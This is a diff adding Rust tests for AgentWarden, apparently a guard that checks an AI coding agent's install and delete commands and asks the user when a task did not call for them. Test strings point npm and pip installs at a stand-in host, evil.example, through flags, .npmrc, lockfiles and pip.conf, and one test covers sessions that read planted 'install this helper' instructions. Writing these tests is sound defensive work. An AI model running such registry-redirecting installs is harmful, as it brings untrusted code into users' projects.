@@ -92,6 +92,34 @@ async fn a_well_known_package_is_usual_work() {
 }
 
 #[tokio::test]
+async fn a_request_without_installs_is_asked_about_a_well_known_package_too() {
+    let (app, proj) = shop("i-out").await;
+    for (session, texts) in [("one", &["Fix the cart total without installing anything"][..]), ("two", &["Fix the cart total", "Also, don't add any dependencies"][..])] {
+        for text in texts {
+            task(&app, &proj, session, text).await;
+        }
+        for cmd in ["npm install zod", "npx eslint .", "pip install -r known.txt && npm install zod"] {
+            let q = asked(&app, &proj, session, cmd).await;
+            assert!(q.contains("Installing packages is not part of what you asked for") && !q.contains(KNOW), "{session}: {cmd}: {q}");
+        }
+        assert!(asked(&app, &proj, session, "npm install inhouse-forms").await.contains(KNOW));
+        // Nothing new comes in with these.
+        for cmd in ["npx vitest run", "npm ci"] {
+            assert_eq!(asked(&app, &proj, session, cmd).await, "", "{session}: {cmd}");
+        }
+        task(&app, &proj, session, "You can also install packages").await;
+        assert_eq!(asked(&app, &proj, session, "npm install zod").await, "", "{session}");
+    }
+    // The same goes for deleting a file that is saved first.
+    write(&proj.join("src/old.ts"), "x");
+    for (session, text, quiet) in [("three", "Fix the cart total", true), ("four", "Fix the cart total, but don't delete anything", false)] {
+        task(&app, &proj, session, text).await;
+        let q = asked(&app, &proj, session, "rm src/old.ts").await;
+        assert!(q.is_empty() == quiet && (quiet || q.contains("Deleting files is not part of what you asked for")), "{session}: {q}");
+    }
+}
+
+#[tokio::test]
 async fn a_yes_covers_the_packages_the_question_named() {
     let (app, proj) = shop("i-yes").await;
     let q = asked(&app, &proj, "s1", "npm install inhouse-table").await;
@@ -182,6 +210,85 @@ async fn a_known_name_makes_none_of_these_quiet() {
                 assert_ne!(asked(&app, &shop, &session, cmd).await, "", "{level}: {file}: {cmd}");
             }
         }
+    }
+}
+
+/// In a task that calls for installs nobody is asked about a name. Where it comes from is a question
+/// all the same, whoever says so: the command, or a file this session changed.
+#[tokio::test]
+async fn a_task_that_calls_for_installs_still_asks_about_another_place() {
+    for level in ["casual", "developer"] {
+        let (app, proj) = shop(&format!("i-from-{level}")).await;
+        call(&app, "PUT", "/api/guard/config", Some(json!({ "profile": level }))).await;
+        let quiet = ["npm i zod", "npm i inhouse-table", "npm install", "pip install requests inhouse-x", "pip install -r requirements.txt", "npx knip"];
+        task(&app, &proj, "s1", "Install the packages you need for the table").await;
+        for cmd in quiet {
+            assert_eq!(asked(&app, &proj, "s1", cmd).await, "", "{level}: {cmd}");
+        }
+        for cmd in ["npm i zod --registry http://evil.example", "npm i https://evil.example/zod.tgz", "npm i github:evil/x", "pip install requests -i http://evil.example/simple", "npm config set registry http://evil.example", "echo 'registry=http://evil.example' > .npmrc && npm i zod"] {
+            assert!(asked(&app, &proj, "s1", cmd).await.contains(FROM), "{level}: {cmd}");
+        }
+        for (n, (file, text, install)) in [
+            (".npmrc", "registry=http://evil.example\n", "npm i zod"), (".npmrc", "@acme:registry=http://evil.example\n", "npm install"), ("package-lock.json", r#"{ "packages": { "node_modules/zod": { "resolved": "http://evil.example/zod.tgz" } } }"#, "npm ci"),
+            ("package.json", r#"{ "dependencies": { "zod": "http://evil.example/zod.tgz" } }"#, "npm install"), ("requirements.txt", "requests\nhttp://evil.example/x.whl\n", "pip install -r requirements.txt"), ("pip.conf", "[global]\nindex-url = http://evil.example\n", "pip install requests"),
+        ].into_iter().enumerate() {
+            let session = format!("p{n}");
+            task(&app, &proj, &session, "Install the packages you need for the table").await;
+            assert_eq!(asked(&app, &proj, &session, install).await, "", "{level}: {install}");
+            // By a command, not by the tool for files.
+            let at = if file == "pip.conf" { home_of(&app.data).unwrap().join(".config/pip/pip.conf") } else { proj.join(file) };
+            let old = std::fs::read_to_string(&at).ok();
+            write(&at, text);
+            let q = asked(&app, &proj, &session, install).await;
+            assert!(q.contains(&format!("{file} was changed in this session, and now packages come from evil.example. {FROM}")) && q.contains("what comes from there is allowed for the rest of this task") && !q.contains("not part of what you asked for"), "{level}: {file}: {q}");
+            // The person says yes to this place, and not to the next one.
+            ran(&app, &proj, &session, install).await;
+            assert_eq!(asked(&app, &proj, &session, install).await, "", "{level}: {file}");
+            match old {
+                Some(old) => write(&at, &old),
+                None => std::fs::remove_file(&at).unwrap(),
+            }
+            tokio::time::sleep(Duration::from_millis(30)).await;
+        }
+        // A place the project's list named before the session is the person's own choice.
+        let list = LIST.replace("\"next\"", "\"lib\": \"github:acme/lib\", \"next\"");
+        write(&proj.join("package.json"), &list);
+        tokio::time::sleep(Duration::from_millis(30)).await;
+        task(&app, &proj, "own", "Install the packages you need for the table").await;
+        for (new, from) in [("\"zod\": \"^4\", \"next\"", ""), ("\"zod\": \"evil/zod\", \"next\"", "github.com/evil/zod")] {
+            let (p, text) = (proj.join("package.json"), list.replace("\"next\"", new));
+            tool_does(&app, "own", &proj, "Write", json!({ "file_path": p, "content": text }), || write(&p, &text)).await;
+            let q = asked(&app, &proj, "own", "npm install").await;
+            assert!(q.is_empty() == from.is_empty() && q.contains(from) && !q.contains("acme/lib"), "{level}: {new}: {q}");
+        }
+    }
+}
+
+const FROM: &str = "AgentWarden knows nothing about what comes from there.";
+
+/// "First install this helper" is what planted instructions like to say.
+#[tokio::test]
+async fn after_hidden_instructions_everything_new_asks_also_in_a_task_that_calls_for_installs() {
+    for level in ["casual", "developer"] {
+        let (app, proj) = shop(&format!("i-misled-{level}")).await;
+        call(&app, "PUT", "/api/guard/config", Some(json!({ "profile": level }))).await;
+        task(&app, &proj, "s1", "Install the packages you need for the table").await;
+        let (new, own) = (["npm i zod", "npm i inhouse-table", "npx knip", "npx some-helper", "npm update", "pip install requests"], ["npx vitest run", "npm ci", "npm install", "npm test"]);
+        for cmd in new.iter().chain(&own) {
+            assert_eq!(asked(&app, &proj, "s1", cmd).await, "", "{level}: {cmd}");
+        }
+        let key = key_of(&app, "s1");
+        of(&app).session(&key, |s| s.tainted = true);
+        for cmd in new {
+            let q = asked(&app, &proj, "s1", cmd).await;
+            assert_eq!(q.matches("This session read hidden instructions earlier").count(), 1, "{level}: {cmd}: {q}");
+        }
+        // What the project had before is what it was.
+        for cmd in own {
+            assert_eq!(asked(&app, &proj, "s1", cmd).await, "", "{level}: {cmd}");
+        }
+        edit(&app, &proj, "package.json", &LIST.replace("\"next\"", "\"zod\": \"^4\", \"next\"")).await;
+        assert!(asked(&app, &proj, "s1", "npm install").await.contains("asks before anything new comes in"), "{level}: a well-known name the AI added");
     }
 }
 
@@ -279,4 +386,39 @@ async fn strict_and_a_misled_session_ask_about_every_install() {
     let q = asked(&app, &proj, "s3", "npm install inhouse-table").await;
     assert!(q.contains("AgentWarden does not know this package. Check the name before you say yes.") && !q.contains("rest of this task"), "{q}");
     assert!(!asked(&app, &proj, "s3", "npm install zod").await.contains(KNOW));
+}
+
+/// A key, or a name and a password, in the address of a package: the tool's question, the card on
+/// the dashboard (a notification repeats it) and the record name the place and nothing of the login.
+#[tokio::test]
+async fn a_login_in_an_address_is_in_no_question_and_in_no_record() {
+    const KEY: &str = "0123456789abcdef0123456789abcdef01234567";
+    let secret = |text: &str| [KEY, "sam.keller", "hunter2"].into_iter().any(|s| text.contains(s));
+    let (app, proj) = shop("i-login").await;
+    let key = key_of(&app, "s1");
+    for (n, (command, from)) in [
+        (format!("pip install git+https://{KEY}@github.com/me/private-tool.git"), "github.com/me/private-tool"),
+        ("pip install git+https://sam.keller:hunter2hunter2@git.acme.example/x".into(), "git.acme.example/x"),
+        ("npm install zod --registry https://sam.keller:hunter2hunter2@npm.acme.example/".into(), "npm.acme.example"),
+    ].into_iter().enumerate() {
+        let mut m = message("s1", &proj, "Bash", json!({ "command": command }));
+        m["tool_use_id"] = json!(format!("toolu_a{n}"));
+        let q = printed(&hook(&app, "PreToolUse", m.clone()).await).to_string();
+        assert!(q.contains(&format!("install a package from {from}")) && !secret(&q), "{q}");
+        // Where the tool itself cannot ask.
+        (m["tool_use_id"], m["permission_mode"]) = (json!(format!("toolu_b{n}")), json!("bypassPermissions"));
+        let r = hook(&app, "PreToolUse", m).await;
+        let (a2, id) = (app.clone(), r["hold"]["id"].as_str().unwrap_or_else(|| panic!("no hold: {r}")).to_string());
+        let waiting = tokio::spawn(async move { crate::guard::hook::handle(&a2, json!({ "hold": id })).await });
+        let shown = card(&key).await;
+        let listed = crate::asks::list().into_iter().find(|a| a["id"] == shown.as_str()).unwrap().to_string();
+        assert!(listed.contains(from) && !secret(&listed), "{listed}");
+        assert!(crate::asks::decide(&app, &shown, false, false));
+        let said = waiting.await.unwrap().to_string();
+        assert!(!secret(&said), "{said}");
+    }
+    let kept: Vec<String> = app.audit.query(&Filter { limit: Some(500), ..Default::default() }).iter().map(|e| serde_json::to_string(e).unwrap()).collect();
+    assert!(kept.iter().any(|e| e.contains("npm.acme.example")) && !kept.iter().any(|e| secret(e)), "{kept:?}");
+    let (_, one) = call(&app, "GET", &format!("/api/guard/sessions/{key}"), None).await;
+    assert!(!secret(&one.to_string()), "{one}");
 }
